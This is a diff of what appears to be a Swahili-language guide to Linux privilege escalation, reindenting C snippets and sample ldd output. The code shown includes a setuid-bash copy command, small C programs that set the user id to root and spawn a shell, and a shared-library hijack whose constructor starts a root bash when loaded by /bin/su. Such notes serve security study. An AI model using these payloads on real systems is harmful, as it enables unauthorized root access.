@@ -15,9 +15,9 @@ cp /bin/bash /tmp/b && chmod +s /tmp/b
 ```c
 //gcc payload.c -o payload
 int main(void){
-setresuid(0, 0, 0); //Set as user suid user
-system("/bin/sh");
-return 0;
+    setresuid(0, 0, 0); //Set as user suid user
+    system("/bin/sh");
+    return 0;
 }
 ```
 
@@ -28,9 +28,9 @@ return 0;
 #include <sys/types.h>
 
 int main(){
-setuid(getuid());
-system("/bin/bash");
-return 0;
+    setuid(getuid());
+    system("/bin/bash");
+    return 0;
 }
 ```
 
@@ -41,11 +41,11 @@ return 0;
 #include <unistd.h>
 
 int main(void) {
-char *const paramList[10] = {"/bin/bash", "-p", NULL};
-const int id = 1000;
-setresuid(id, id, id);
-execve(paramList[0], paramList, NULL);
-return 0;
+    char *const paramList[10] = {"/bin/bash", "-p", NULL};
+    const int id = 1000;
+    setresuid(id, id, id);
+    execve(paramList[0], paramList, NULL);
+    return 0;
 }
 ```
 ## Kuandika upya faili ili kuongeza privileges
@@ -64,14 +64,14 @@ Hizi ni faili na interfaces za kawaida za kudhibiti local privileges: `/etc/pass
 Kagua shared libraries zinazotumiwa na binary; katika mfano huu, kagua `/bin/su` kwa kutumia `ldd`.<sup>[[9]](#references)</sup>
 ```bash
 ldd /bin/su
-linux-vdso.so.1 (0x00007ffef06e9000)
-libpam.so.0 => /lib/x86_64-linux-gnu/libpam.so.0 (0x00007fe473676000)
-libpam_misc.so.0 => /lib/x86_64-linux-gnu/libpam_misc.so.0 (0x00007fe473472000)
-libaudit.so.1 => /lib/x86_64-linux-gnu/libaudit.so.1 (0x00007fe473249000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fe472e58000)
-libdl.so.2 => /lib/x86_64-linux-gnu/libdl.so.2 (0x00007fe472c54000)
-libcap-ng.so.0 => /lib/x86_64-linux-gnu/libcap-ng.so.0 (0x00007fe472a4f000)
-/lib64/ld-linux-x86-64.so.2 (0x00007fe473a93000)
+        linux-vdso.so.1 (0x00007ffef06e9000)
+        libpam.so.0 => /lib/x86_64-linux-gnu/libpam.so.0 (0x00007fe473676000)
+        libpam_misc.so.0 => /lib/x86_64-linux-gnu/libpam_misc.so.0 (0x00007fe473472000)
+        libaudit.so.1 => /lib/x86_64-linux-gnu/libaudit.so.1 (0x00007fe473249000)
+        libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fe472e58000)
+        libdl.so.2 => /lib/x86_64-linux-gnu/libdl.so.2 (0x00007fe472c54000)
+        libcap-ng.so.0 => /lib/x86_64-linux-gnu/libcap-ng.so.0 (0x00007fe472a4f000)
+        /lib64/ld-linux-x86-64.so.2 (0x00007fe473a93000)
 ```
 `ldd` huripoti dependencies za shared-object, huku dynamic linker ikitumia metadata ya ELF na kanuni zake za utafutaji kuzipakia wakati wa runtime.<sup>[[9]](#references)[[10]](#references)</sup>
 
@@ -102,9 +102,9 @@ void inject()__attribute__((constructor));
 
 void inject()
 {
-setuid(0);
-setgid(0);
-system("/bin/bash");
+    setuid(0);
+    setgid(0);
+    system("/bin/bash");
 }
 ```
 Ikiwa replacement itapakiwa kwa mafanikio na mchakato wa privileged **`/bin/su`**, constructor hii inaweza kuanzisha **`/bin/bash`** kwa privileges za mchakato huo; matokeo kamili hutegemea mazingira.<sup>[[10]](#references)[[15]](#references)</sup>
